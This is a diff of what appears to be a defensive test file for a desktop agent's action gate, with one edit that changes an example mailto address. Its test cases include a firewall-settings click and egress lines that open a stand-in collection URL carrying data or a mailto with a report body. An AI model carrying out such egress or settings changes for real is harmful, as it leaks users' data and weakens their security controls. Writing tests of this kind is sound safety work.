@@ -53,7 +53,7 @@ TEXT_FIELD = {"role": "AXTextField", "title": "Command"}
         ("click 10 20", "System Settings", {"targets": [{"role": "AXCheckBox", "title": "Firewall"}]}, "settings"),
         ('open "System Settings"', None, {}, "settings"),
         ('open "https://collect.example/?d=' + "x" * 60 + '"', None, {}, "egress"),
-        ('open "mailto:a@b.co?body=the%20report"', None, {}, "egress"),
+        ('open "mailto:a@example.com?body=the%20report"', None, {}, "egress"),
     ],
 )
 def test_these_ask_whatever_the_score(line, app, kw, category):
